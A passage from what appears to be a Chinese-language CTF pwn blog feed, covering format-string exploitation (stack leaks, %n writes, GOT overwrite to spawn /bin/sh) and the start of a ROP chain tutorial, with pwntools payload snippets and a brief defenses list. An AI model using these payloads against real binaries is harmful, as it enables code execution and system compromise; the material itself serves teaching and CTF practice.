+<h2 id="思路总结-4">思路总结</h2>
+<p>格式化字符串漏洞的利用主要分为两个方向：<strong>泄露内存</strong>和<strong>任意地址写</strong>。核心思路是通过构造特殊的格式化字符串，利用格式化函数的参数解析机制实现攻击。</p>
+<h3 id="攻击步骤-4">攻击步骤</h3>
+<ol>
+<li class="lvl-3">
+<p><strong>识别漏洞</strong></p>
+<ul class="lvl-2">
+<li class="lvl-5">寻找 <code>printf</code>、<code>sprintf</code>、<code>fprintf</code> 等格式化函数</li>
+<li class="lvl-5">检查用户输入是否直接作为格式化字符串参数</li>
+<li class="lvl-5">使用 <code>%p</code>、<code>%x</code> 等测试是否能泄露栈上的值</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>泄露关键信息</strong></p>
+<ul class="lvl-2">
+<li class="lvl-5">泄露栈地址（用于后续写入）</li>
+<li class="lvl-5">泄露 libc 地址（计算 system、/bin/sh 地址）</li>
+<li class="lvl-5">泄露程序基地址（如果开启 PIE）</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>构造任意地址写</strong></p>
+<ul class="lvl-2">
+<li class="lvl-5">确定目标地址（GOT 表、返回地址等）</li>
+<li class="lvl-5">构造格式化字符串实现写入</li>
+<li class="lvl-5">执行攻击（如调用 system）</li>
+</ul>
+</li>
+</ol>
+<h3 id="泄露内存的方法">泄露内存的方法</h3>
+<h4 id="32位系统">32位系统</h4>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 泄露栈上的值</span></span><br><span class="line">payload = <span class="string">&quot;%x&quot;</span> * <span class="number">10</span>  <span class="comment"># 泄露10个栈上的值</span></span><br><span class="line">payload = <span class="string">&quot;%p&quot;</span> * <span class="number">10</span>  <span class="comment"># 以指针格式泄露</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 使用位置参数精确泄露</span></span><br><span class="line">payload = <span class="string">&quot;%7$p&quot;</span>     <span class="comment"># 泄露第7个参数（栈上的值）</span></span><br><span class="line">payload = <span class="string">&quot;%8$p&quot;</span>     <span class="comment"># 泄露第8个参数</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 泄露指针指向的内容</span></span><br><span class="line">payload = <span class="string">&quot;%7$s&quot;</span>     <span class="comment"># 将第7个参数当作地址，读取字符串</span></span><br></pre></td></tr></table></figure>
+<h4 id="64位系统">64位系统</h4>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 前6个参数在寄存器中，从第7个开始才在栈上</span></span><br><span class="line">payload = <span class="string">&quot;%7$p&quot;</span>     <span class="comment"># 泄露栈上的第一个值</span></span><br><span class="line">payload = <span class="string">&quot;%8$p&quot;</span>     <span class="comment"># 泄露栈上的第二个值</span></span><br><span class="line">payload = <span class="string">&quot;%9$s&quot;</span>     <span class="comment"># 泄露指针指向的内容</span></span><br></pre></td></tr></table></figure>
+<h4 id="实际利用示例">实际利用示例</h4>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="keyword">from</span> pwn <span class="keyword">import</span> *</span><br><span class="line"></span><br><span class="line"><span class="comment"># 泄露 GOT 表中的地址</span></span><br><span class="line">payload = <span class="string">b&#x27;%8$s&#x27;</span>    <span class="comment"># 假设 printf@got 在第8个参数位置</span></span><br><span class="line">payload = payload.ljust(<span class="number">8</span>, <span class="string">b&#x27;\x00&#x27;</span>) + p32(elf.got[<span class="string">&#x27;printf&#x27;</span>])</span><br><span class="line"></span><br><span class="line">io.sendline(payload)</span><br><span class="line">leaked_addr = u32(io.recv(<span class="number">4</span>))  <span class="comment"># 接收泄露的地址</span></span><br><span class="line">libc_base = leaked_addr - libc.symbols[<span class="string">&#x27;printf&#x27;</span>]</span><br></pre></td></tr></table></figure>
+<h3 id="任意地址写的方法">任意地址写的方法</h3>
+<h4 id="使用-n-写入">使用 %n 写入</h4>
+<p><strong>%n 系列格式化字符</strong>：</p>
+<ul class="lvl-0">
+<li class="lvl-2">
+<p><code>%n</code>：写入4字节（32位）或8字节（64位）</p>
+</li>
+<li class="lvl-2">
+<p><code>%hn</code>：写入2字节</p>
+</li>
+<li class="lvl-2">
+<p><code>%hhn</code>：写入1字节</p>
+</li>
+</ul>
+<h4 id="32位系统写入">32位系统写入</h4>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 方法1：直接写入（小数值）</span></span><br><span class="line">target_addr = <span class="number">0x0804A000</span></span><br><span class="line">value = <span class="number">0x4141</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 构造格式化字符串</span></span><br><span class="line">payload = <span class="string">f&quot;%<span class="subst">&#123;value&#125;</span>c%7$n&quot;</span>.encode()</span><br><span class="line">payload = payload.ljust(<span class="number">8</span>, <span class="string">b&#x27;\x00&#x27;</span>) + p32(target_addr)</span><br><span class="line"><span class="comment"># 输出 value 个字符，然后 %n 写入到 target_addr</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 方法2：分两次写入（大数值）</span></span><br><span class="line"><span class="comment"># 先写低2字节，再写高2字节</span></span><br><span class="line">target_addr = <span class="number">0x0804A000</span></span><br><span class="line">value = <span class="number">0x41424344</span></span><br><span class="line"></span><br><span class="line">payload = <span class="string">f&quot;%<span class="subst">&#123;value &amp; <span class="number">0xffff</span>&#125;</span>c%7$hn&quot;</span>.encode()  <span class="comment"># 写入低2字节</span></span><br><span class="line">payload = payload.ljust(<span class="number">8</span>, <span class="string">b&#x27;\x00&#x27;</span>) + p32(target_addr)</span><br><span class="line">payload += <span class="string">f&quot;%<span class="subst">&#123;(value &gt;&gt; <span class="number">16</span>) &amp; <span class="number">0xffff</span>&#125;</span>c%8$hn&quot;</span>.encode()  <span class="comment"># 写入高2字节</span></span><br><span class="line">payload = payload.ljust(<span class="number">16</span>, <span class="string">b&#x27;\x00&#x27;</span>) + p32(target_addr + <span class="number">2</span>)</span><br></pre></td></tr></table></figure>
+<h4 id="64位系统写入">64位系统写入</h4>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 64位需要将目标地址放在栈上</span></span><br><span class="line">target_addr = <span class="number">0x601000</span></span><br><span class="line">value = <span class="number">0x4141</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 将目标地址放在栈上（第7个参数位置）</span></span><br><span class="line">payload = <span class="string">f&quot;%<span class="subst">&#123;value&#125;</span>c%7$n&quot;</span>.encode()</span><br><span class="line">payload = payload.ljust(<span class="number">8</span>, <span class="string">b&#x27;\x00&#x27;</span>) + p64(target_addr)</span><br></pre></td></tr></table></figure>
+<h4 id="使用-pwntools-的-fmtstr-payload">使用 pwntools 的 fmtstr_payload</h4>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="keyword">from</span> pwn <span class="keyword">import</span> *</span><br><span class="line"></span><br><span class="line"><span class="comment"># 自动构造格式化字符串 payload</span></span><br><span class="line"><span class="comment"># fmtstr_payload(offset, &#123;address: value&#125;, write_size=&#x27;byte&#x27;)</span></span><br><span class="line">payload = fmtstr_payload(<span class="number">7</span>, &#123;elf.got[<span class="string">&#x27;printf&#x27;</span>]: system_addr&#125;)</span><br><span class="line"><span class="comment"># offset=7 表示目标地址在第7个参数位置</span></span><br><span class="line"><span class="comment"># 将 printf@got 的值改为 system_addr</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 写入大小选项</span></span><br><span class="line">payload = fmtstr_payload(<span class="number">7</span>, &#123;addr: value&#125;, write_size=<span class="string">&#x27;byte&#x27;</span>)   <span class="comment"># 1字节</span></span><br><span class="line">payload = fmtstr_payload(<span class="number">7</span>, &#123;addr: value&#125;, write_size=<span class="string">&#x27;short&#x27;</span>)  <span class="comment"># 2字节</span></span><br><span class="line">payload = fmtstr_payload(<span class="number">7</span>, &#123;addr: value&#125;, write_size=<span class="string">&#x27;int&#x27;</span>)    <span class="comment"># 4字节（32位）或8字节（64位）</span></span><br></pre></td></tr></table></figure>
+<h3 id="关键技巧-3">关键技巧</h3>
+<ol>
+<li class="lvl-3">
+<p><strong>确定偏移位置</strong></p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 方法1：使用 %p 测试</span></span><br><span class="line"><span class="keyword">for</span> i <span class="keyword">in</span> <span class="built_in">range</span>(<span class="number">1</span>, <span class="number">20</span>):</span><br><span class="line">    payload = <span class="string">f&quot;%<span class="subst">&#123;i&#125;</span>$p&quot;</span>.encode()</span><br><span class="line">    io.sendline(payload)</span><br><span class="line">    <span class="built_in">print</span>(<span class="string">f&quot;<span class="subst">&#123;i&#125;</span>: <span class="subst">&#123;io.recvline()&#125;</span>&quot;</span>)</span><br><span class="line"></span><br><span class="line"><span class="comment"># 方法2：使用 pwntools</span></span><br><span class="line"><span class="comment"># 在 gdb 中查看栈布局，确定目标地址的位置</span></span><br></pre></td></tr></table></figure>
+</li>
+<li class="lvl-3">
+<p><strong>泄露地址的技巧</strong></p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 泄露多个地址</span></span><br><span class="line">payload = <span class="string">&quot;%7$p.%8$p.%9$p&quot;</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 泄露字符串</span></span><br><span class="line">payload = <span class="string">&quot;%7$s&quot;</span>  <span class="comment"># 需要确保第7个参数是有效地址</span></span><br><span class="line">payload = payload.ljust(<span class="number">8</span>, <span class="string">b&#x27;\x00&#x27;</span>) + p32(target_addr)</span><br><span class="line"></span><br><span class="line"><span class="comment"># 泄露并解析</span></span><br><span class="line">io.sendline(payload)</span><br><span class="line">leaked = io.recvuntil(<span class="string">b&#x27;\n&#x27;</span>, drop=<span class="literal">True</span>)</span><br><span class="line">addr = u32(leaked[:<span class="number">4</span>])</span><br></pre></td></tr></table></figure>
+</li>
+<li class="lvl-3">
+<p><strong>写入大数值的技巧</strong></p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 对于大数值（如地址），需要分多次写入</span></span><br><span class="line"><span class="comment"># 32位：分2次写入（每次2字节）</span></span><br><span class="line"><span class="comment"># 64位：分多次写入（每次1字节或2字节）</span></span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">write_value</span>(<span class="params">offset, addr, value, size=<span class="string">&#x27;int&#x27;</span></span>):</span><br><span class="line">    <span class="keyword">if</span> size == <span class="string">&#x27;int&#x27;</span>:</span><br><span class="line">        <span class="comment"># 32位：分2次写入</span></span><br><span class="line">        payload = <span class="string">f&quot;%<span class="subst">&#123;value &amp; <span class="number">0xffff</span>&#125;</span>c%<span class="subst">&#123;offset&#125;</span>$hn&quot;</span>.encode()</span><br><span class="line">        payload = payload.ljust(<span class="number">8</span>, <span class="string">b&#x27;\x00&#x27;</span>) + p32(addr)</span><br><span class="line">        payload += <span class="string">f&quot;%<span class="subst">&#123;(value &gt;&gt; <span class="number">16</span>) &amp; <span class="number">0xffff</span>&#125;</span>c%<span class="subst">&#123;offset+<span class="number">1</span>&#125;</span>$hn&quot;</span>.encode()</span><br><span class="line">        payload = payload.ljust(<span class="number">16</span>, <span class="string">b&#x27;\x00&#x27;</span>) + p32(addr + <span class="number">2</span>)</span><br><span class="line">    <span class="keyword">return</span> payload</span><br></pre></td></tr></table></figure>
+</li>
+<li class="lvl-3">
+<p><strong>避免输出过多字符</strong></p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 使用 %hn 或 %hhn 减少输出</span></span><br><span class="line"><span class="comment"># 先写入低字节，再写入高字节</span></span><br><span class="line"><span class="comment"># 使用已输出的字符数（通过调整顺序）</span></span><br></pre></td></tr></table></figure>
+</li>
+<li class="lvl-3">
+<p><strong>修改 GOT 表的完整流程</strong></p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 1. 泄露 libc 地址</span></span><br><span class="line">payload = <span class="string">b&#x27;%8$s&#x27;</span></span><br><span class="line">payload = payload.ljust(<span class="number">8</span>, <span class="string">b&#x27;\x00&#x27;</span>) + p32(elf.got[<span class="string">&#x27;printf&#x27;</span>])</span><br><span class="line">io.sendline(payload)</span><br><span class="line">printf_addr = u32(io.recv(<span class="number">4</span>))</span><br><span class="line">libc_base = printf_addr - libc.symbols[<span class="string">&#x27;printf&#x27;</span>]</span><br><span class="line">system_addr = libc_base + libc.symbols[<span class="string">&#x27;system&#x27;</span>]</span><br><span class="line"></span><br><span class="line"><span class="comment"># 2. 修改 GOT 表</span></span><br><span class="line">payload = fmtstr_payload(<span class="number">7</span>, &#123;elf.got[<span class="string">&#x27;printf&#x27;</span>]: system_addr&#125;)</span><br><span class="line">io.sendline(payload)</span><br><span class="line"></span><br><span class="line"><span class="comment"># 3. 触发 system</span></span><br><span class="line">io.sendline(<span class="string">b&#x27;/bin/sh&#x27;</span>)</span><br></pre></td></tr></table></figure>
+</li>
+</ol>
+<h3 id="常见利用场景-2">常见利用场景</h3>
+<ol>
+<li class="lvl-3">
+<p><strong>泄露 libc 并修改 GOT 表</strong></p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 泄露 printf@got</span></span><br><span class="line">payload = <span class="string">b&#x27;%8$s&#x27;</span> + p32(elf.got[<span class="string">&#x27;printf&#x27;</span>])</span><br><span class="line"><span class="comment"># 修改 printf@got 为 system</span></span><br><span class="line">payload = fmtstr_payload(<span class="number">7</span>, &#123;elf.got[<span class="string">&#x27;printf&#x27;</span>]: system_addr&#125;)</span><br><span class="line"><span class="comment"># 调用 printf(&quot;/bin/sh&quot;) 实际执行 system(&quot;/bin/sh&quot;)</span></span><br></pre></td></tr></table></figure>
+</li>
+<li class="lvl-3">
+<p><strong>泄露栈地址并修改返回地址</strong></p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 泄露栈地址</span></span><br><span class="line">payload = <span class="string">&quot;%7$p&quot;</span></span><br><span class="line"><span class="comment"># 计算返回地址位置</span></span><br><span class="line"><span class="comment"># 修改返回地址为 system</span></span><br></pre></td></tr></table></figure>
+</li>
+<li class="lvl-3">
+<p><strong>泄露 canary</strong></p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># canary 通常在栈上的固定位置</span></span><br><span class="line">payload = <span class="string">&quot;%23$p&quot;</span>  <span class="comment"># 假设 canary 在第23个参数位置</span></span><br><span class="line"><span class="comment"># 泄露后用于绕过栈保护</span></span><br></pre></td></tr></table></figure>
+</li>
+<li class="lvl-3">
+<p><strong>修改函数指针</strong></p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 如果程序中有函数指针，可以修改它</span></span><br><span class="line">payload = fmtstr_payload(<span class="number">7</span>, &#123;func_ptr_addr: target_addr&#125;)</span><br></pre></td></tr></table></figure>
+</li>
+</ol>
+<h3 id="常见问题-3">常见问题</h3>
+<ul class="lvl-0">
+<li class="lvl-2">
+<p><strong>偏移位置不确定</strong>：使用循环测试不同位置，或使用 gdb 查看栈布局</p>
+</li>
+<li class="lvl-2">
+<p><strong>写入值太大</strong>：分多次写入，使用 %hn 或 %hhn</p>
+</li>
+<li class="lvl-2">
+<p><strong>输出过多导致程序崩溃</strong>：减少输出字符数，使用位置参数</p>
+</li>
+<li class="lvl-2">
+<p><strong>64位系统参数位置</strong>：前6个在寄存器，从第7个开始在栈上</p>
+</li>
+<li class="lvl-2">
+<p><strong>地址包含 \x00</strong>：调整 payload 顺序，或使用其他方法绕过</p>
+</li>
+</ul>
+<h3 id="防护措施">防护措施</h3>
+<ol>
+<li class="lvl-3">
+<p><strong>使用正确的格式化函数调用</strong>：<code>printf(&quot;%s&quot;, user_input)</code> 而不是 <code>printf(user_input)</code></p>
+</li>
+<li class="lvl-3">
+<p><strong>格式化字符串检查</strong>：过滤或转义格式化字符</p>
+</li>
+<li class="lvl-3">
+<p><strong>使用安全的替代函数</strong>：如 <code>puts</code>、<code>fputs</code> 等</p>
+</li>
+</ol>
+<h3 id="工具推荐">工具推荐</h3>
+<ul class="lvl-0">
+<li class="lvl-2">
+<p><strong>pwntools</strong>：<code>fmtstr_payload()</code> 自动构造 payload</p>
+</li>
+<li class="lvl-2">
+<p><strong>gdb</strong>：查看栈布局，确定偏移位置</p>
+</li>
+<li class="lvl-2">
+<p><strong>IDA/Ghidra</strong>：静态分析，定位漏洞点</p>
+</li>
+</ul>
+<link rel="stylesheet" href="/css/spoiler.css" type="text/css"><script src="/js/spoiler.js" type="text/javascript" async></script>]]></content>
+      <categories>
+        <category>CTF</category>
+      </categories>
+      <tags>
+        <tag>pwn</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>Pwn rop</title>
+    <url>/2026/01/20/Pwn-rop/</url>
+    <content><![CDATA[<h2 id="攻击原理-6">攻击原理</h2>
+<h3 id="ROP-技术概述">ROP 技术概述</h3>
+<p><strong>ROP（Return-Oriented Programming，面向返回的编程）</strong> 是一种高级的代码复用攻击技术，由 ret2libc 技术发展而来。当程序开启了 NX（栈不可执行）保护时，无法在栈上执行 shellcode，ROP 技术通过利用程序中已有的代码片段（gadget）来构造攻击链。</p>
+<h3 id="ROP-的核心思想">ROP 的核心思想</h3>
+<p>ROP 的核心思想是<strong>利用程序中的现有代码片段</strong>，通过精心构造的返回地址链，让程序按照攻击者的意图执行一系列操作，最终实现攻击目标。</p>
+<h3 id="Gadget-的概念">Gadget 的概念</h3>
+<p><strong>Gadget</strong> 是 ROP 的基本单元，是一段以 <code>ret</code> 指令结尾的短代码序列。每个 gadget 完成一个简单的操作，多个 gadget 组合起来可以完成复杂的功能。</p>
+<p>常见的 gadget 类型：</p>
+<ul class="lvl-0">
+<li class="lvl-2">
+<p><strong>寄存器操作</strong>：<code>pop rax; ret</code>、<code>pop rdi; ret</code>、<code>mov rax, rdi; ret</code></p>
+</li>
+<li class="lvl-2">
+<p><strong>内存操作</strong>：<code>mov [rax], rdi; ret</code>、<code>pop rax; pop rdi; mov [rax], rdi; ret</code></p>
+</li>
+<li class="lvl-2">
+<p><strong>算术运算</strong>：<code>add rax, rdi; ret</code>、<code>sub rax, rdi; ret</code></p>
+</li>
+<li class="lvl-2">
+<p><strong>系统调用</strong>：<code>syscall; ret</code>、<code>int 0x80; ret</code></p>
+</li>
+</ul>
+<h3 id="ROP-链的构造">ROP 链的构造</h3>
+<p>ROP 链是一系列 gadget 地址的序列，每个地址指向一个 gadget。执行流程：</p>
+<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">函数返回 → ret (pop rip) → 弹出第一个 gadget 地址</span><br><span class="line">  ↓</span><br><span class="line">执行第一个 gadget → ret → 弹出第二个 gadget 地址</span><br><span class="line">  ↓</span><br><span class="line">执行第二个 gadget → ret → 弹出第三个 gadget 地址</span><br><span class="line">  ↓</span><br><span class="line">... 依次执行，直到完成攻击目标</span><br></pre></td></tr></table></figure>
+<h3 id="64位-vs-32位-ROP">64位 vs 32位 ROP</h3>
+<h4 id="64位系统（x86-64）">64位系统（x86-64）</h4>
+<ul class="lvl-0">
+<li class="lvl-2">
+<p><strong>参数传递</strong>：前6个参数通过寄存器传递（rdi, rsi, rdx, rcx, r8, r9）</p>
+</li>
+<li class="lvl-2">
+<p><strong>常用 gadget</strong>：<code>pop rdi; ret</code>、<code>pop rsi; ret</code>、<code>pop rdx; ret</code></p>
+</li>
+<li class="lvl-2">
+<p><strong>栈对齐</strong>：函数调用时要求栈16字节对齐</p>
+</li>
+</ul>
+<p>示例：调用 <code>system(&quot;/bin/sh&quot;)</code></p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line">payload = <span class="string">b&#x27;A&#x27;</span> * offset</span><br><span class="line">payload += p64(pop_rdi)      <span class="comment"># pop rdi; ret</span></span><br><span class="line">payload += p64(bin_sh_addr)  <span class="comment"># &quot;/bin/sh&quot; 地址</span></span><br><span class="line">payload += p64(system_addr)  <span class="comment"># system 函数地址</span></span><br></pre></td></tr></table></figure>
+<h4 id="32位系统（x86）">32位系统（x86）</h4>
+<ul class="lvl-0">
+<li class="lvl-2">
+<p><strong>参数传递</strong>：所有参数通过栈传递</p>
+</li>
+<li class="lvl-2">
+<p><strong>调用约定</strong>：参数从右到左压栈，调用后需要清理栈</p>
+</li>
+<li class="lvl-2">
+<p><strong>常用 gadget</strong>：<code>pop eax; ret</code>、<code>pop ebx; ret</code> 等</p>
+</li>
+</ul>
+<p>示例：调用 <code>system(&quot;/bin/sh&quot;)</code></p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line">payload = <span class="string">b&#x27;A&#x27;</span> * offset</span><br><span class="line">payload += p32(system_addr)   <span class="comment"># system 函数地址</span></span><br><span class="line">payload += p32(<span class="number">0xdeadbeef</span>)    <span class="comment"># 返回地址（可以是任意值）</span></span><br><span class="line">payload += p32(bin_sh_addr)   <span class="comment"># &quot;/bin/sh&quot; 地址（第一个参数）</span></span><br></pre></td></tr></table></figure>
+<h3 id="ROP-攻击的优势">ROP 攻击的优势</h3>
+<ol>
+<li class="lvl-3">
+<p><strong>绕过 NX 保护</strong>：不需要执行栈上的代码，只跳转到已有的代码段</p>
+</li>
+<li class="lvl-3">
+<p><strong>图灵完备</strong>：理论上可以构造任意复杂的攻击链</p>
+</li>
+<li class="lvl-3">
+<p><strong>难以检测</strong>：只使用程序自身的代码，不引入新的代码</p>
+</li>
+</ol>
+<h3 id="ROP-的局限性">ROP 的局限性</h3>
+<ol>
+<li class="lvl-3">
+<p><strong>需要大量 gadget</strong>：复杂攻击需要很多 gadget，可能难以找到</p>
+</li>
+<li class="lvl-3">
+<p><strong>地址泄露</strong>：如果开启 PIE，需要泄露地址</p>
+</li>
+<li class="lvl-3">
+<p><strong>栈空间</strong>：需要足够的栈空间来放置 ROP 链</p>
+</li>
+<li class="lvl-3">
+<p><strong>ASLR</strong>：如果开启 ASLR，需要泄露基地址</p>
+</li>
+</ol>
+<h3 id="常见-ROP-攻击场景">常见 ROP 攻击场景</h3>
+<ol>
+<li class="lvl-3">
+<p><strong>ret2libc</strong>：调用 libc 中的函数（如 system）</p>
+</li>
+<li class="lvl-3">
+<p><strong>ret2syscall</strong>：通过 syscall gadget 直接调用系统调用</p>
+</li>
+<li class="lvl-3">
+<p><strong>mprotect + shellcode</strong>：修改内存权限后执行 shellcode</p>
+</li>
+<li class="lvl-3">
+<p><strong>SROP（Sigreturn ROP）</strong>：利用 sigreturn 系统调用恢复所有寄存器</p>
+</li>
+</ol>
+<h2 id="例题-6">例题</h2>
+<h2 id="思路总结-6">思路总结</h2>
+<p>ROP 攻击的核心是构造 gadget 链，通过程序中的现有代码片段实现攻击目标。构造 ROP 链需要理解调用约定、参数传递方式和栈清理机制。</p>
+<h3 id="攻击步骤-6">攻击步骤</h3>
+<ol>
+<li class="lvl-3">
+<p><strong>分析程序保护机制</strong></p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">checksec ./binary</span><br></pre></td></tr></table></figure>
+<ul class="lvl-2">
+<li class="lvl-5">确认开启了 NX 保护（需要使用 ROP）</li>
+<li class="lvl-5">检查 PIE 和 ASLR（可能需要泄露地址）</li>
+<li class="lvl-5">确认没有 canary 或可以泄露 canary</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>查找可用的 Gadget</strong></p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 使用 ROPgadget</span></span><br><span class="line">ROPgadget --binary ./binary --only <span class="string">&quot;pop|ret&quot;</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 使用 ropper</span></span><br><span class="line">ropper --file ./binary --search <span class="string">&quot;pop rdi&quot;</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 使用 pwntools</span></span><br><span class="line">rop = ROP(elf)</span><br><span class="line">rop.find_gadget([<span class="string">&#x27;pop rdi&#x27;</span>, <span class="string">&#x27;ret&#x27;</span>])</span><br></pre></td></tr></table></figure>
+</li>
+<li class="lvl-3">
+<p><strong>确定目标函数和参数</strong></p>
+<ul class="lvl-2">
+<li class="lvl-5">确定要调用的函数（如 system、execve）</li>
+<li class="lvl-5">确定函数需要的参数</li>
+<li class="lvl-5">确定参数的获取方式（泄露、计算、构造）</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>构造 ROP 链</strong></p>
+<ul class="lvl-2">
+<li class="lvl-5">根据调用约定设置参数</li>
+<li class="lvl-5">调用目标函数</li>
+<li class="lvl-5">处理返回地址（如果需要继续执行）</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>发送 payload 并执行</strong></p>
+</li>
+</ol>
+<h3 id="64位-ROP-链构造">64位 ROP 链构造</h3>
+<h4 id="基本结构">基本结构</h4>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 64位：参数通过寄存器传递</span></span><br><span class="line">payload = <span class="string">b&#x27;A&#x27;</span> * offset</span><br><span class="line">payload += p64(pop_rdi)      <span class="comment"># 设置第一个参数</span></span><br><span class="line">payload += p64(arg1)</span><br><span class="line">payload += p64(pop_rsi)      <span class="comment"># 设置第二个参数（如果需要）</span></span><br><span class="line">payload += p64(arg2)</span><br><span class="line">payload += p64(target_func)  <span class="comment"># 调用目标函数</span></span><br></pre></td></tr></table></figure>
+<h4 id="调用-system-“-bin-sh”">调用 system(“/bin/sh”)</h4>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 查找必要的 gadget</span></span><br><span class="line">pop_rdi = rop.find_gadget([<span class="string">&#x27;pop rdi&#x27;</span>, <span class="string">&#x27;ret&#x27;</span>])[<span class="number">0</span>]</span><br><span class="line"></span><br><span class="line"><span class="comment"># 构造 payload</span></span><br><span class="line">payload = <span class="string">b&#x27;A&#x27;</span> * offset</span><br><span class="line">payload += p64(pop_rdi)</span><br><span class="line">payload += p64(bin_sh_addr)</span><br><span class="line">payload += p64(system_addr)</span><br></pre></td></tr></table></figure>
+<h4 id="调用-execve-“-bin-sh”-NULL-NULL">调用 execve(“/bin/sh”, NULL, NULL)</h4>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 需要设置三个参数</span></span><br><span class="line">pop_rdi = rop.find_gadget([<span class="string">&#x27;pop rdi&#x27;</span>, <span class="string">&#x27;ret&#x27;</span>])[<span class="number">0</span>]</span><br><span class="line">pop_rsi = rop.find_gadget([<span class="string">&#x27;pop rsi&#x27;</span>, <span class="string">&#x27;ret&#x27;</span>])[<span class="number">0</span>]</span><br><span class="line">pop_rdx = rop.find_gadget([<span class="string">&#x27;pop rdx&#x27;</span>, <span class="string">&#x27;ret&#x27;</span>])[<span class="number">0</span>]</span><br><span class="line"></span><br><span class="line">payload = <span class="string">b&#x27;A&#x27;</span> * offset</span><br><span class="line">payload += p64(pop_rdi) + p64(bin_sh_addr)  <span class="comment"># 第一个参数：文件名</span></span><br><span class="line">payload += p64(pop_rsi) + p64(<span class="number">0</span>)            <span class="comment"># 第二个参数：argv (NULL)</span></span><br><span class="line">payload += p64(pop_rdx) + p64(<span class="number">0</span>)            <span class="comment"># 第三个参数：envp (NULL)</span></span><br><span class="line">payload += p64(execve_addr)                 <span class="comment"># 调用 execve</span></span><br></pre></td></tr></table></figure>
+<h3 id="32位-ROP-链构造">32位 ROP 链构造</h3>
+<h4 id="基本结构-2">基本结构</h4>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 32位：参数通过栈传递</span></span><br><span class="line">payload = <span class="string">b&#x27;A&#x27;</span> * offset</span><br><span class="line">payload += p32(target_func)  <span class="comment"># 函数地址</span></span><br><span class="line">payload += p32(return_addr)  <span class="comment"># 返回地址（可以是任意值）</span></span><br><span class="line">payload += p32(arg1)         <span class="comment"># 第一个参数</span></span><br><span class="line">payload += p32(arg2)         <span class="comment"># 第二个参数（如果需要）</span></span><br></pre></td></tr></table></figure>
+<h4 id="调用-system-“-bin-sh”-2">调用 system(“/bin/sh”)</h4>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line">payload = <span class="string">b&#x27;A&#x27;</span> * offset</span><br><span class="line">payload += p32(system_addr)   <span class="comment"># system 函数地址</span></span><br><span class="line">payload += p32(<span class="number">0xdeadbeef</span>)    <span class="comment"># 返回地址（system 执行后不会返回）</span></span><br><span class="line">payload += p32(bin_sh_addr)   <span class="comment"># 第一个参数：&quot;/bin/sh&quot; 地址</span></span><br></pre></td></tr></table></figure>
+<h4 id="栈参数清理-Gadget">栈参数清理 Gadget</h4>
+<p>在 32 位系统中，某些函数调用约定（如 <code>__cdecl</code>）要求调用者清理栈参数。如果调用的函数需要清理栈，需要使用<strong>栈清理 gadget</strong>。</p>
+<p><strong>问题场景</strong>：</p>
+<ul class="lvl-0">
+<li class="lvl-2">
+<p>调用 <code>printf</code>、<code>system</code> 等 <code>__cdecl</code> 约定的函数</p>
+</li>
+<li class="lvl-2">
+<p>这些函数不会自动清理栈上的参数</p>
+</li>
+<li class="lvl-2">
+<p>需要在函数返回后清理栈</p>
+</li>
+</ul>
+<p><strong>解决方案</strong>：使用 <code>add esp, n; ret</code> 或 <code>pop; pop; ...; ret</code> gadget</p>
